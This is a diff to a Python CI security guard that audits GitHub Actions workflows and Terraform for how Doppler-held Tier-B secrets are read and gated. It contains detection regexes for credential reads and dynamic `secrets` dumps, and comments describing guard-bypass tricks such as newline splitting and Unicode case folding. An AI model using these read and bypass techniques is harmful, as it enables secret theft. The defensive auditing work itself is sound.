@@ -14,15 +14,19 @@
 #            outside the loader) and AC7b (the state-bucket writers are Tier B, their backend
 #            credentials come from `TF_STATE_AWS_*` first, and every local `.sh` state-writer
 #            sources its ambient `AWS_*` pair from a Tier-B name too — limb 3, G1k, #10990).
-#   Guard 2  every `doppler run` reachable from a Tier-B job carries `--preserve-env`, so a value
+#   Guard 2  every `doppler run` reachable from a Tier-B job carries `--preserve-env` when it
+#            reads a branch-writable config or must preserve loader-exported pins, so a value
 #            the loader exported is never replaced by a same-named value from a Tier-A-writable
 #            Doppler config (ADR-241 D6). `DOPPLER_TOKEN_WRITE` has read/write on `prd_terraform`
 #            until operator step O11, so until then a branch actor can still plant a value there;
 #            `--preserve-env` makes a planted value inert BY CONSTRUCTION rather than by trusting
-#            that nobody plants one.
+#            that nobody plants one. The single carved-out invocation is the generic bulk-read
+#            mode inside scripts/lib/doppler-read.sh: it exists to inject the canonical root
+#            config (soleur/prd in practice), where a stale caller value must NOT win, and its
+#            direct behavioral suite pins the no-preserve contract.
 #   Guard 4  THE HIGHEST-SEVERITY GUARD IN THIS FILE. Every `removed { from = … }` block in
 #            `apps/web-platform/infra/*.tf`, `.../git-data-root-key/*.tf` and `.../lb-staging/*.tf`
-#            carries `lifecycle { destroy = false }` and is reached by the apply that owns its
+#            (the three GUARD4_ROOTS) carries `lifecycle { destroy = false }` and is reached by the apply that owns its
 #            root. `doppler_secret.github_app_id` and `doppler_secret.github_app_private_key` pin
 #            `config = "prd"` — they are the soleur-ai App's LIVE RUNTIME IDENTITY, the key the web
 #            app mints every connected user's installation token from, not a Terraform bookkeeping
@@ -198,12 +202,33 @@ ENV_SECRETS = ["DOPPLER_TOKEN_INFRA_PRIVILEGED", "DOPPLER_TOKEN_WRITE", "DOPPLER
                # #9927 D2-2 / #12158 — the inngest write-path replacement. ENVIRONMENT-scoped on
                # `inngest-cutover` (main-only + required-reviewer), so any job naming it is Tier-B
                # classified and must declare a Tier-B `environment:` (the G1b/G1c rows).
-               "DOPPLER_TOKEN_INNGEST_CUTOVER_WRITE"]
-TIER_B_NAMES = ["DOPPLER_TOKEN_TF", "HCLOUD_TOKEN", "CF_API_TOKEN_R2",
+               "DOPPLER_TOKEN_INNGEST_CUTOVER_WRITE", "DOPPLER_TOKEN_DEPLOY_CHANNEL",
+               # #13623-B -- the R2 read token for soleur-r2-account-tokens/prd, an environment secret on
+               # `infra-privileged`. G8e pins WHO names it; this membership makes G1b/G1c force a literal
+               # Tier-B environment on any job that does.
+               "DOPPLER_TOKEN_R2_ACCOUNT_TOKENS",
+               # #10582 G1b -- the SSH bridge read token for soleur-ssh-bridge/prd, an environment secret on
+               # `ssh-bridge`, `infra-privileged`, `web-platform-infra-apply`, and `workspaces-luks-cutover`.
+               # Membership makes G1b/G1c force a Tier-B environment on any job that names it.
+               "DOPPLER_TOKEN_SSH_BRIDGE"]
+# #9294 PR-B — the deploy-channel family. Tier-B membership is what makes G1g's
+# no-non-loader-read row apply to the trio: a `doppler secrets get <trio>` with
+# `-c prd_terraform` (or a prd_terraform DOPPLER_CONFIG env) outside the loader
+# is RED. The job-level environment boundary is G1l. Split literals: this file's
+# own embedded scanner machinery already carries counted invocation shapes, so a
+# contiguous literal trio stem would key census rows here. Name-keyed rather than
+# positional: appending another Tier-B name must never change which names G1l owns.
+DEPLOY_CHANNEL_TRIO_NAMES = ["WEBHOOK_" + "DEPLOY_SECRET", "CF_ACCESS_" + "CLIENT_ID", "CF_ACCESS_" + "CLIENT_SECRET"]
+# #10582 G1b PR-B — the SSH bridge trio family. Tier-B membership enforces G1g (both workflow steps
+# and composite actions) and G1l (literal Tier-B environment on every naming job). Split literals so
+# this census file never holds contiguous literal trio stems.
+SSH_BRIDGE_TRIO_NAMES = ["CI_SSH_ACCESS_" + "TOKEN_ID", "CI_SSH_ACCESS_" + "TOKEN_SECRET", "DEPLOY_SSH_" + "PRIVATE_KEY"]
+TIER_B_NAMES = ["DOPPLER_TOKEN_TF", "HCLOUD_TOKEN", "CF_API_TOKEN_R2", "CF_API_TOKEN_R2_SOLEUR",
                 "GITHUB_INFRA_APP_ID", "GITHUB_INFRA_APP_INSTALLATION_ID", "GITHUB_INFRA_APP_PRIVATE_KEY",
                 "TF_STATE_AWS_ACCESS_KEY_ID", "TF_STATE_AWS_SECRET_ACCESS_KEY",
-                "GIT_DATA_ROOT_STATE_AWS_ACCESS_KEY_ID", "GIT_DATA_ROOT_STATE_AWS_SECRET_ACCESS_KEY"]
-TIER_B_ENVIRONMENTS = {"infra-privileged", "web-platform-infra-apply", "inngest-cutover", "workspaces-luks-cutover"}
+                "GIT_DATA_ROOT_STATE_AWS_ACCESS_KEY_ID", "GIT_DATA_ROOT_STATE_AWS_SECRET_ACCESS_KEY",
+                *DEPLOY_CHANNEL_TRIO_NAMES, *SSH_BRIDGE_TRIO_NAMES]
+TIER_B_ENVIRONMENTS = {"infra-privileged", "web-platform-infra-apply", "inngest-cutover", "workspaces-luks-cutover", "deploy-channel", "ssh-bridge"}
 PRIV_STATE_BUCKET = "soleur-terraform-state"
 LOADER_REL = os.path.join("actions", "infra-credentials", "action.yml")
 GUARD4_ROOTS = ["apps/web-platform/infra", "apps/web-platform/infra/git-data-root-key", "apps/web-platform/infra/lb-staging"]
@@ -219,9 +244,10 @@ DOPPLER_RUN = re.compile(r"doppler\s+run\b")
 # `doppler run` wrapper fail-closes" is a sentence, not an invocation. A census anchored on the bare
 # token scores every one of those, so the anchor is SYNTACTIC: the token must sit where a command
 # can start (line start, or after `|`, `;`, `&&`, `||`, `(`, `$(`, `{`, `!`, `then`, `do`, `else`,
-# optionally behind VAR=value prefixes), on a line that is not a shell comment.
+# optionally behind VAR=value prefixes and one `timeout N[smhd]` prefix, #12742 R3), on a line that is not a shell comment.
+# Guard 2's `doppler run` census does not rely on this list: it counts every hit in shell code (in_code), see invocations().
 CMD_POS = re.compile(r"(?:^|[|;&({!]|\$\(|&&|\|\||\bthen\b|\bdo\b|\belse\b)\s*"
-                     r"(?:[A-Za-z_][A-Za-z0-9_]*=[^\s]*\s+)*$")
+                     r"(?:[A-Za-z_][A-Za-z0-9_]*=[^\s]*\s+)*(?:timeout\s+[0-9]+[smhd]?\s+)?$")
 
 HEREDOC_OPEN = re.compile(r"<<-?\s*[\"\']?([A-Za-z_][A-Za-z0-9_]*)[\"\']?")
 
@@ -249,9 +275,39 @@ def in_quotes(line, idx):
         i += 1
     return sq or dq
 
-def cmd_sites(body, pat):
+def in_code(line, idx):
+    """True when `idx` is in shell CODE: outside every quoted span, or inside a `$( )` command
+    substitution (which re-opens code even inside double quotes: `OUT="$(doppler run ...)"`).
+    A stack scanner, unlike in_quotes, because the substitution nests."""
+    st = ["c"]
+    i = 0
+    while i < idx and i < len(line):
+        c, top = line[i], st[-1]
+        if c == "\\" and top != "s":
+            i += 2
+            continue
+        if top == "s":
+            if c == "'":
+                st.pop()
+        elif c == "$" and line[i + 1:i + 2] == "(":
+            st.append("p")
+            i += 1
+        elif top == "d":
+            if c == '"':
+                st.pop()
+        elif c == "'":
+            st.append("s")
+        elif c == '"':
+            st.append("d")
+        elif c == ")" and top == "p":
+            st.pop()
+        i += 1
+    return st[-1] in ("c", "p")
+
+def cmd_sites(body, pat, any_pos=False):
     """(line, match) for every `pat` hit that sits in command position on a non-comment,
-    non-HEREDOC line.
+    non-HEREDOC line. With any_pos, a hit in shell CODE (in_code) counts whatever precedes it;
+    only a hit inside a quoted string still needs CMD_POS (Guard 2's fail-closed census).
 
     The heredoc skip is load-bearing, not tidiness. This repo's workflows print operator
     instructions out of heredocs and `echo` bodies -- "re-run wrapped in `doppler run -p
@@ -296,15 +352,80 @@ def cmd_sites(body, pat):
             # census to exactly those.
             if printing and in_quotes(line, m.start()):
                 continue
-            if CMD_POS.search(line[:m.start()]):
+            if CMD_POS.search(line[:m.start()]) or (any_pos and in_code(line, m.start())):
                 yield line, m
         if h:
             pending = h.group(1)
 
 SEC_REF = re.compile(r"secrets\s*\.\s*(" + "|".join(ENV_SECRETS) + r")(?![A-Za-z0-9_])", re.I)
-DYNAMIC = re.compile(r"tojson\s*\(\s*secrets\s*\)|secrets\s*\[", re.I)
 ENV_EXPR = re.compile(r"\$\{\{\s*env\.([A-Za-z_][A-Za-z0-9_]*)\s*\}\}")
 CONT = re.compile(r"\\\n\s*")
+# dynamic-secrets-scanner:start
+# Expression-scoped non-static `secrets` allowlist (#13832): inside every GitHub Actions
+# `${{ ... }}` expression (parsed with GHA single-quote `''` rules -- never `\` escapes --
+# and fail-closed on unterminated `${{`) and every case-insensitive `if:` value, any
+# standalone `secrets` context identifier NOT immediately followed by an ASCII-space-only
+# static `.NAME` dereference reds this row. Restricting whitespace to ` *` (not `\s*`) closes
+# the cross-guard `jdump` newline/tab bypass where `\n`/`\t` becomes `\\n`/`\\t` in JSON.
+DYNAMIC = re.compile(
+    r"(?<![A-Za-z0-9_.-])secrets(?![A-Za-z0-9_-])(?! *\. *[A-Za-z_][A-Za-z0-9_]*)",
+    re.I,
+)
+
+def extract_gha_exprs(s):
+    """Every `${{ ... }}` expression body in `s`, respecting GHA single-quoted strings
+    (where ONLY `''` escapes a quote, never `\\`). Fail-closed: an unterminated `${{`
+    extends to end-of-string so nothing hides behind it."""
+    exprs = []
+    i, n = 0, len(s)
+    while i < n:
+        j = s.find("${{", i)
+        if j < 0:
+            break
+        k = j + 3
+        in_sq = False
+        while k < n:
+            c = s[k]
+            if in_sq:
+                if c == "'":
+                    if k + 1 < n and s[k + 1] == "'":
+                        k += 2
+                        continue
+                    in_sq = False
+                k += 1
+            else:
+                if c == "'":
+                    in_sq = True
+                    k += 1
+                elif c == "}" and k + 1 < n and s[k + 1] == "}":
+                    exprs.append(s[j + 3:k])
+                    k += 2
+                    break
+                else:
+                    k += 1
+        else:
+            exprs.append(s[j + 3:])
+        i = k
+    return exprs
+
+def has_dynamic_secrets(node, key=None):
+    """True if any YAML string key or value in `node` contains a non-static `secrets`
+    reference inside a `${{ ... }}` expression or a case-insensitive `if:` value."""
+    if isinstance(node, dict):
+        for k, v in node.items():
+            if isinstance(k, str) and any(DYNAMIC.search(e) for e in extract_gha_exprs(k)):
+                return True
+            if has_dynamic_secrets(v, k if isinstance(k, str) else None):
+                return True
+        return False
+    if isinstance(node, list):
+        return any(has_dynamic_secrets(v, None) for v in node)
+    if isinstance(node, str):
+        if isinstance(key, str) and key.lower() == "if":
+            return bool(DYNAMIC.search(node))
+        return any(DYNAMIC.search(e) for e in extract_gha_exprs(node))
+    return False
+# dynamic-secrets-scanner:end
 
 def jdump(v):
     return json.dumps(v, default=str)
@@ -314,7 +435,7 @@ files = []
 for sub in ("workflows", "actions"):
     for dp, _dn, fn in os.walk(os.path.join(GHDIR, sub)):
         for f in fn:
-            if f.endswith((".yml", ".yaml")):
+            if f.lower().endswith((".yml", ".yaml")):
                 files.append(os.path.join(dp, f))
 files.sort()
 tracked = []
@@ -330,7 +451,7 @@ missing = [t for t in tracked if os.path.realpath(os.path.join(REPO, t)) not in 
 # Global flags before `secrets`, flags before the name, and a quoted name are all the same
 # read (#9360 review): `doppler -p soleur secrets get --plain "GITHUB_APP_PRIVATE_KEY"`. The
 # argument runs stop at a shell separator, so a later command on the line is not absorbed.
-APP_PEM_READ = re.compile(r"doppler\s+(?:[^\s;|&)]+\s+)*?secrets\s+get\s+(?:[^\s;|&)]+\s+)*?[\"']?(GITHUB_APP_PRIVATE_KEY)\b")
+APP_PEM_READ = re.compile(r"doppler\s+(?:[^\s;|&)]+\s+)*?secrets\s+get\s+(?:[^\s;|&)]+\s+)*?[\"']?((?:CUSTOMER_)?GITHUB_APP_PRIVATE_KEY)\b")
 # Anchored on the `if`, not on the `[[`: cmd_sites tests what precedes the MATCH START for a
 # command boundary, and a bare `[[` is preceded by `if ` -- which is a keyword, not a boundary
 # token, so the match was rejected at all four live sites. Starting at `if` puts the match at
@@ -377,6 +498,46 @@ for p in files:
     except Exception:
         parse_err.append(rel); continue
     docs[rel] = (doc if isinstance(doc, dict) else {}, text)
+
+# RAW scalars for opt-in values and expression walking (#13199 P3 review, #13832): yaml.safe_load
+# turns `yes`/`on`/`True` into a bool, which the walker used to read back as "true" -- green for a
+# value the loader refuses. This loader drops ONLY the bool resolver, so every unquoted scalar stays
+# the string Actions passes on.
+class _G8StrLoader(yaml.SafeLoader):
+    pass
+def _g8_construct_mapping(loader, node, deep=False):
+    seen = set()
+    for key_node, _ in node.value:
+        k = loader.construct_object(key_node, deep=deep)
+        if k in seen:
+            raise yaml.constructor.ConstructorError(
+                "while constructing a mapping", node.start_mark,
+                "found duplicate key %r" % (k,), key_node.start_mark)
+        seen.add(k)
+    return loader.construct_mapping(node, deep=deep)
+_G8StrLoader.add_constructor(yaml.resolver.BaseResolver.DEFAULT_MAPPING_TAG, _g8_construct_mapping)
+_G8StrLoader.yaml_implicit_resolvers = {
+    ch: [(tag, rx) for tag, rx in rs if tag != "tag:yaml.org,2002:bool"]
+    for ch, rs in yaml.SafeLoader.yaml_implicit_resolvers.items()}
+_g8_raw = {}
+def raw_doc(rel, text):
+    """The _G8StrLoader parse of one docs entry, parsed ONCE and shared by G1e, raw_steps, G8e and G8h
+    (perf P3: G8e used to re-parse all ~120 docs, ~5.8s CPU per run). G1e eagerly warms _g8_raw for
+    every docs entry ahead of G4e/G8e/G8h. Records parse exceptions and non-dict non-None YAML roots
+    into parse_err so callers never treat a malformed or non-mapping file as an empty compliant dict."""
+    if rel not in _g8_raw:
+        try:
+            d = yaml.load(text, Loader=_G8StrLoader)
+        except Exception:
+            if rel not in parse_err:
+                parse_err.append(rel)
+            d = None
+        if d is not None and not isinstance(d, dict):
+            if rel not in parse_err:
+                parse_err.append(rel)
+            d = None
+        _g8_raw[rel] = d if isinstance(d, dict) else {}
+    return _g8_raw[rel]
 
 # ── 2. job model ───────────────────────────────────────────────────────────────────
 def env_arms(raw):
@@ -428,6 +589,18 @@ def env_arms(raw):
 class Job(object):
     pass
 
+def wf_triggers(doc):
+    """A workflow's trigger NAMES, from every `on:` form: a scalar, a list or a mapping (#13054 review:
+    the mapping-only read left `on: [pull_request_target]` with no triggers, so G1f never looked)."""
+    on = doc.get("on") if "on" in doc else doc.get(True)
+    if isinstance(on, str):
+        return {on}
+    if isinstance(on, list):
+        return {str(x) for x in on}
+    if isinstance(on, dict):
+        return {str(k) for k in on}
+    return set()
+
 jobs = []
 for rel, (doc, text) in sorted(docs.items()):
     wenv = {k: str(v) for k, v in (doc.get("env") or {}).items()}
@@ -439,10 +612,11 @@ for rel, (doc, text) in sorted(docs.items()):
         j.id = "%s::%s" % (rel, jn)
         j.env = dict(wenv); j.env.update({k: str(v) for k, v in (body.get("env") or {}).items()})
         j.has_env_key = "environment" in body
-        j.arms = env_arms(body.get("environment"))
+        j.env_raw = body.get("environment")
+        j.arms = env_arms(j.env_raw)
         j.steps = [s for s in (body.get("steps") or []) if isinstance(s, dict)]
         j.dump = jdump(body)
-        j.triggers = list((doc.get("on") or doc.get(True) or {}).keys()) if isinstance(doc.get("on") or doc.get(True), dict) else []
+        j.triggers = sorted(wf_triggers(doc))
         jobs.append(j)
 
 def resolve(j, s):
@@ -497,9 +671,11 @@ def tf_roots():
                 roots.add(os.path.relpath(dp, REPO))
     return sorted(roots)
 
-def block_bodies(text, opener):
+def block_bodies(text, opener, src=None):
     """Brace-counted bodies of every block whose opening line matches `opener` (a compiled regex
-    anchored at line start, optional indentation allowed for the removed/moved openers). Returns (match, body)."""
+    anchored at line start, optional indentation allowed for the removed/moved openers). Returns (match, body).
+    `src`, when given, is a same-length original of `text`: braces are counted on `text` (a scrubbed copy) and
+    the body is sliced from `src`, so a brace inside a string or heredoc cannot move a block's end."""
     res = []
     for m in opener.finditer(text):
         i = text.index("{", m.end() - 1) if "{" not in m.group(0) else m.start() + m.group(0).index("{")
@@ -512,7 +688,7 @@ def block_bodies(text, opener):
                 if depth == 0:
                     break
             k += 1
-        res.append((m, text[i + 1:k]))
+        res.append((m, (text if src is None else src)[i + 1:k]))
     return res
 
 RES_OPEN = re.compile(r'^resource\s+"([A-Za-z0-9_]+)"\s+"([A-Za-z0-9_]+)"\s*\{', re.M)
@@ -565,8 +741,9 @@ tf_root_files = {r: tf_files(r) for r in tf_roots()}
 n_tf = sum(len(v) for v in tf_root_files.values())
 print("IPT_TF_SCANNED=%d" % n_tf, file=sys.stderr)
 
-# environment name map + main policies
-env_name_of, main_policy_envs = {}, set()
+# environment name map + main policies (env_body_of keeps each env resource's body so
+# G1d-bis can inspect its deployment_branch_policy block)
+env_name_of, env_body_of, main_policy_envs = {}, {}, set()
 policy_bodies = []
 for r, fl in tf_root_files.items():
     for p in fl:
@@ -577,6 +754,7 @@ for r, fl in tf_root_files.items():
                 lit = re.search(r'^\s*environment\s*=\s*"([^"]+)"', b, re.M)
                 if lit:
                     env_name_of[nm] = lit.group(1)
+                    env_body_of[lit.group(1)] = b
             elif typ == "github_repository_environment_deployment_policy":
                 policy_bodies.append(b)
 for b in policy_bodies:
@@ -608,9 +786,44 @@ tierb = [j for j in jobs if j.tier_b]
 print("IPT_TIERB=%s" % " ".join(sorted(j.id for j in tierb)), file=sys.stderr)
 
 # ── Guard 1 ────────────────────────────────────────────────────────────────────────
-no_env = [j.id for j in tierb if not j.has_env_key]
+# A local reusable-workflow CALLER (`uses: ./.github/workflows/<f>.yml`) cannot carry `environment:`
+# (GitHub rejects the key on a calling job), yet it MUST pass an environment secret by name: one the
+# caller does not pass resolves to "" in the called workflow, with no error (GitHub docs, "Reuse
+# workflows" -> using environment secrets; #12873 dropped it to satisfy this row, so the bastion
+# route read an empty token and HELD). Such a caller is covered when the called file is a
+# `workflow_call` workflow in this census and at least one of its jobs is Tier B, and every Tier-B
+# job there declares an `environment:` whose arms are all Tier-B environments: that environment
+# gates the run and supplies the secret's value. A remote `uses:` (`owner/repo/...@ref`) is never
+# covered, because its jobs are not in this census. Two more limits (#13054 security review, 3 rounds):
+#   * the caller's triggers must ALL be in an ALLOWLIST of events a third party cannot start with
+#     their own code in reach. The called job runs with the CALLER's `github` context, and G1f reads
+#     only the called job's own trigger (`workflow_call`), so it never sees a head checkout. Events
+#     that run on the DEFAULT-BRANCH ref while carrying PR or fork data (`pull_request_target`,
+#     `workflow_run`, `issue_comment`, `check_suite`, `issues`, ...) are admitted by the main-only
+#     policy. A caller that is itself `workflow_call` runs in its TOP caller's context, which this
+#     row cannot see from the middle, so nested chains fail closed. A denylist missed the events
+#     nobody listed, so this is an allowlist; widen it only with a reason per event;
+#   * a "caller" that also carries `steps:`, `runs-on:` or `environment:` is not a pure call (GitHub
+#     rejects one), so its own body must not ride on the callee's environment.
+REUSABLE_CALLER_ALLOWED_TRIGGERS = {"push", "workflow_dispatch", "schedule"}
+REUSABLE_LOCAL = re.compile(r"^\./\.github/(workflows/[^/@\s]+\.ya?ml)$")
+def reusable_caller_covered(j):
+    m = REUSABLE_LOCAL.match(str(j.body.get("uses") or "").strip())
+    if not m:
+        return False
+    if any(k in j.body for k in ("steps", "runs-on", "environment")):
+        return False
+    if not j.triggers or not set(j.triggers) <= REUSABLE_CALLER_ALLOWED_TRIGGERS:
+        return False
+    called = [c for c in jobs if c.rel == m.group(1)]
+    tb = [c for c in called if c.tier_b]
+    return (bool(called) and "workflow_call" in called[0].triggers and bool(tb)
+            and all(c.has_env_key and c.arms and all(a in TIER_B_ENVIRONMENTS for a in c.arms) for c in tb))
+no_env = [j.id for j in tierb if not j.has_env_key and not reusable_caller_covered(j)]
 check("G1b: every Tier-B job declares an `environment:` key (AC2b; a Tier-B job with none reads no "
-      "environment secret and fails closed the moment the legacy fallback goes) [%d Tier-B jobs]" % len(tierb),
+      "environment secret and fails closed the moment the legacy fallback goes; a local reusable-workflow "
+      "caller, which cannot carry one, is covered when every Tier-B job it calls declares a Tier-B "
+      "environment) [%d Tier-B jobs]" % len(tierb),
       not no_env, no_env[:8])
 
 # (#9755) An EMPTY arm (`|| ''` / `|| ""`) is a resolvable outcome but not an environment NAME:
@@ -621,7 +834,7 @@ check("G1b: every Tier-B job declares an `environment:` key (AC2b; a Tier-B job 
 # state write against the privileged bucket (G1h), a loader call carrying a
 # `doppler-token-legacy` fallback (the first G1j `''`-arm clause), and an unconditional
 # step-level or job-level reference to the repo-scoped privileged names DOPPLER_TOKEN_WRITE /
-# DOPPLER_TOKEN_GIT_DATA_ROOT / DOPPLER_TOKEN_INNGEST_ARM (the sibling clauses). The bad arms
+# DOPPLER_TOKEN_GIT_DATA_ROOT (the sibling clauses). The bad arms
 # this row collects are the NON-EMPTY
 # result literals outside the set — comparison operands have already been stripped by
 # env_arms. G1h and G6a keep `all(a in TIER_B_ENVIRONMENTS)` with NO `''` exemption —
@@ -643,9 +856,35 @@ check("G1d: every tier_b_environment, and every environment a Tier-B job declare
       "`github_repository_environment_deployment_policy` with branch_pattern = \"main\" [%d .tf files]" % n_tf,
       n_tf >= 1 and not no_policy, "missing=%s scanned_tf=%d" % (no_policy[:8], n_tf))
 
-dyn = sorted({rel for rel, (doc, _t) in docs.items() if DYNAMIC.search(jdump(doc))})
-check("G1e: no toJSON(secrets) / secrets[...] dynamic secret access anywhere (it would hand every "
-      "secret, the Tier-B ones included, to a job the name census cannot see)", not dyn, dyn[:8])
+# G1d-bis (#9294 review round 1) -- G1d proves the policy RESOURCE names main; the block that
+# ACTIVATES the custom-branch list lives on the `github_repository_environment` itself. Dropping
+# `deployment_branch_policy { custom_branch_policies = true }` leaves the named list unread and
+# the environment admits every branch (deploy-channel-environment.tf calls the pairing
+# load-bearing). The raw resource body is parsed like the scan above -- comments-in-.tf is a
+# documented residual; terraform-target-parity.test.ts strips comments and covers the ratchet
+# members, so a comment cannot satisfy this row for them.
+G1D_CUSTOM = re.compile(r"deployment_branch_policy\s*\{[^{}]*\bcustom_branch_policies\s*=\s*true", re.S)
+no_custom = sorted(e for e in want_policy
+                   if not any(env == e and G1D_CUSTOM.search(body)
+                              for env, body in env_body_of.items()))
+check("G1d-bis: every G1d-covered environment's `github_repository_environment` resource carries "
+      "`deployment_branch_policy { custom_branch_policies = true }` -- the block that ACTIVATES "
+      "the named main-only list (G1d proves the policy resource; without the block the env "
+      "admits all branches) [%d env resources]" % len(env_body_of),
+      n_tf >= 1 and not no_custom, "missing=%s" % no_custom[:8])
+
+dyn = sorted({rel for rel, (_doc, text) in docs.items() if has_dynamic_secrets(raw_doc(rel, text))})
+g1e_parts = []
+if parse_err:
+    g1e_parts.append("unparsed=%s" % parse_err[:8])
+if dyn:
+    g1e_parts.append("dynamic=%s" % dyn[:8])
+if not docs and not parse_err:
+    g1e_parts.append("0 files scanned")
+check("G1e: no non-static `secrets` expression anywhere (`secrets.*`, `secrets[...]`, `toJSON(secrets)`, "
+      "bare `secrets`, or newline/tab-split `secrets . NAME` in `${{ ... }}` or `if:` — it would hand every "
+      "secret, the Tier-B ones included, to a job the name census cannot see)",
+      len(docs) >= 1 and not parse_err and not dyn, " ".join(g1e_parts))
 
 prt = []
 for j in tierb:
@@ -657,8 +896,9 @@ check("G1f: no `pull_request_target` Tier-B job checks out the pull request's ow
       not prt, prt)
 
 # AC3 — a tier_b_names read from prd_terraform outside the loader's legacy arm
-PRD_TF = re.compile(r"(?:-c|--config)[= ]+prd_terraform\b")
-DOPPLER_SECRETS_GET = re.compile(r"doppler\s+secrets\s+get\s+([A-Za-z_][A-Za-z0-9_]*)")
+PRD_TF = re.compile(r"(?:-c|--config)[= ]+['\"]?prd_terraform\b")
+PRD_TF_INLINE = re.compile(r"\bDOPPLER_CONFIG=['\"]?prd_terraform\b")
+DOPPLER_SECRETS_GET = re.compile(r"doppler\s+(?:[^\s;|&)]+\s+)*?secrets\s+get\s+([^;|&)]+)")
 ac3 = []
 # (#9927 item 8b) THERE IS NO SANCTIONED READ ANY MORE. This row used to carry a read-only-first
 # ALLOWANCE (`RO_FIRST`): a Tier-A job could read `HCLOUD_TOKEN` as the second arm of a
@@ -675,11 +915,45 @@ ac3 = []
 # command line, or a step (or job, or workflow) `env:` that sets `DOPPLER_CONFIG: prd_terraform`
 # and lets `doppler` pick it up. The second form is how the infra-validation PR-plan step reads
 # its Hetzner value, and the command-line-only form never saw it.
+# (#10582 G1b PR-B) Walk composite actions under `.github/actions/**/action.y*ml` (excluding
+# LOADER_REL) alongside workflow jobs; inspect full `doppler ... secrets get <args>` command spans
+# (handling flags before secrets/name, quoted names/configs, variadic multi-secret args, and
+# earlier-line `DOPPLER_CONFIG=prd_terraform` assignments in the same step body).
+# with_ci() / ci_key(): the case-insensitive `with:` / `inputs:` key reader (#12158 review SE-1). Defined here, before
+# G1j, its first caller; the full contract sits at the OPT-IN WALKER below.
+# THE FOLD IS .upper() (SEC-9): the runner's OrdinalIgnoreCase compares upper-case mappings, so `ı` (U+0131) and
+# `ſ` (U+017F) match `I` and `S` there. `.lower()` and `.casefold()` both leave them unmatched, so a key spelled
+# `ınngeſt-flip-read-token` would opt in at run time and pass every row. `.upper()` over-matches a few expanding
+# letters (`ß` -> `SS`) that the runner keeps distinct: that reds, never passes.
+def ci_key(k):
+    return k.upper()
+
+def with_ci(w, key):
+    """Every value whose key upper-case-folds to `key`'s, in document order ([] when `w` is not a mapping)."""
+    if not isinstance(w, dict):
+        return []
+    return [w[k] for k in w if isinstance(k, str) and ci_key(k) == ci_key(key)]
+
+TIER_B_NAME_SET = set(TIER_B_NAMES)
 def _cfg_env_is_prd_terraform(j, st):
     for env in (st.get("env"), j.body.get("env"), (docs[j.rel][0].get("env") if isinstance(docs[j.rel][0], dict) else None)):
         if isinstance(env, dict) and str(env.get("DOPPLER_CONFIG", "")).strip() == "prd_terraform":
             return True
     return False
+
+def _g1g_find_hits(body, cfg_env):
+    code_lines = [ln for ln in body.split("\n") if not ln.lstrip().startswith("#")]
+    body_inline_cfg = any(PRD_TF_INLINE.search(ln) for ln in code_lines)
+    hits = []
+    for line, m in cmd_sites(body, DOPPLER_SECRETS_GET):
+        cmd_span = m.group(0)
+        if not (PRD_TF.search(cmd_span) or body_inline_cfg or cfg_env):
+            continue
+        for raw_tok in m.group(1).split():
+            tok = raw_tok.strip("'\"")
+            if tok in TIER_B_NAME_SET:
+                hits.append(tok)
+    return hits
 
 for rel, (doc, text) in sorted(docs.items()):
     if rel == LOADER_REL:
@@ -687,16 +961,20 @@ for rel, (doc, text) in sorted(docs.items()):
     for j in [x for x in jobs if x.rel == rel]:
         for st in j.steps:
             body = str(st.get("run") or "")
-            cfg_env = _cfg_env_is_prd_terraform(j, st)
-            for line, m in cmd_sites(body, DOPPLER_SECRETS_GET):
-                name = m.group(1)
-                if name not in TIER_B_NAMES:
-                    continue
-                if not (PRD_TF.search(line[m.end():]) or cfg_env):
-                    continue
+            for name in _g1g_find_hits(body, _cfg_env_is_prd_terraform(j, st)):
                 ac3.append("%s [%s]" % (j.id, name))
-check("G1g: no workflow step reads a tier_b_names entry from `prd_terraform` (`-c prd_terraform` or a "
-      "DOPPLER_CONFIG env) outside the loader (%s), and there is no read-only-first allowance [AC3, #9927 8b]"
+    if rel.startswith("actions" + os.sep) and isinstance(doc, dict):
+        csteps = (doc.get("runs") or {}).get("steps") if isinstance(doc.get("runs"), dict) else []
+        for si, st in enumerate(csteps or []):
+            if not isinstance(st, dict):
+                continue
+            body = str(st.get("run") or "")
+            senv = st.get("env")
+            cfg_env = isinstance(senv, dict) and str(senv.get("DOPPLER_CONFIG", "")).strip() == "prd_terraform"
+            for name in _g1g_find_hits(body, cfg_env):
+                ac3.append("%s::step[%d] [%s]" % (rel, si, name))
+check("G1g: no workflow or composite action step reads a tier_b_names entry from `prd_terraform` (`-c prd_terraform` or a "
+      "DOPPLER_CONFIG env) outside the loader (%s), and there is no read-only-first allowance [AC3, #9927 8b, #10582]"
       % os.path.join(".github", LOADER_REL), not ac3, sorted(set(ac3))[:8])
 
 # (#9927 item 8b) G1j -- the CALLER INVARIANT that replaces the committed caller-audit file. Every
@@ -710,13 +988,15 @@ check("G1g: no workflow step reads a tier_b_names entry from `prd_terraform` (`-
 G1J_USES = re.compile(r"^[ \t]*-?[ \t]*uses:[ \t]*\./\.github/actions/infra-credentials/?[ \t]*(?:#.*)?$", re.M)
 # (#9755 review, fix round 2) REPO-scoped privileged names resolve on EVERY dispatch —
 # including the unbound `|| ''` one that binds no environment, where ENV-scoped secrets are
-# unreachable but these three are not. The name set: DOPPLER_TOKEN_WRITE and
-# DOPPLER_TOKEN_GIT_DATA_ROOT, plus DOPPLER_TOKEN_INNGEST_ARM — a third repo-scoped read/write
-# Doppler token (github_actions_secret, inngest-arm-write-token.tf) — and DOPPLER_TOKEN_INNGEST_FLIP_READ,
-# the repo-scoped READ-ONLY flip-flag token (#9927): read-only, but repo-scoped, so an unbound `|| ''` consumer still resolves it. Case-insensitive: the
+# unreachable but these are not. The name set: DOPPLER_TOKEN_WRITE and
+# DOPPLER_TOKEN_GIT_DATA_ROOT. DOPPLER_TOKEN_INNGEST_ARM left the set with #14722 (#12158), which removes that repo
+# secret from config; A12-arm-token (test-cf-account-migration-scope.sh) refuses the name in any workflow.
+# DOPPLER_TOKEN_INNGEST_FLIP_READ stays in the set
+# as a RE-ADD GUARD: #12158 PR 2 retires that repo secret (its one consumer reads the Tier-B copy; the secret is gone
+# once PR 2's merge apply has logged the destroy), and a workflow that reads it again must meet this rule. Case-insensitive: the
 # secrets context resolves `secrets.doppler_token_write` as happily as the canonical spelling.
 REPO_SCOPED_PRIV = re.compile(
-    r"(?<![A-Za-z0-9_])(?:DOPPLER_TOKEN_WRITE|DOPPLER_TOKEN_GIT_DATA_ROOT|DOPPLER_TOKEN_INNGEST_ARM|DOPPLER_TOKEN_INNGEST_FLIP_READ)(?![A-Za-z0-9_])",
